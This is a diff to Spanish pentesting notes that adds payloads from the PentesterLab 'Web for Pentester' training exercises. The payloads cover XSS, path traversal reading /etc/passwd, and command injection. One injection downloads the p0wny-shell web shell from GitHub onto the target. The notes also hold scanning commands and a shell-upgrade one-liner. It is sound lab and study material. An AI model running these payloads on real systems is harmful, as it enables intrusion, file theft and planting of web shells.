@@ -88,7 +88,7 @@ Vulnerabilidades web
 
 ` nikto  -C all -host x.x.x.x`
 
-## Wordpress scaner
+## Wordpress scanner
 
 ` wpscan --url http://IP/ --enumerate p`
 ` wpscan --enumerate u --disable-tls-checks --url https://IP:12380/blogblog`
@@ -118,6 +118,21 @@ Una vez obtenida la shell:
 
 	python -c 'import pty;pty.spawn("/bin/bash")'
 
+# Pentester lab
 
+Pruebas extraídas de la web:
+https://pentesterlab.com/exercises/web_for_pentester
+## XSS
 
+      http://172.31.255.111/xss/example1.php?name=%3Cscript%3Ealert(%22HACKER%22)%3C/script%3E
+## File include
+       
+     http://172.31.255.111/fileincl/example1.php?page=../../../../etc/passwd
+     http://172.31.255.111/fileincl/example1.php?page=../../../../etc/passwd%00
+
+## Command exec
+
+    http://172.31.255.111/commandexec/example1.php?ip=127.0.0.1|cat /etc/passwd
+    http://172.31.255.111/commandexec/example1.php?ip=127.0.0.1|wget –no-check-certificate https://raw.githubusercontent.com/flozz/p0wny-shell/master/shell.php
+    http://172.31.255.111/commandexec/example2.php?ip=8.8.8.8%0aid
 
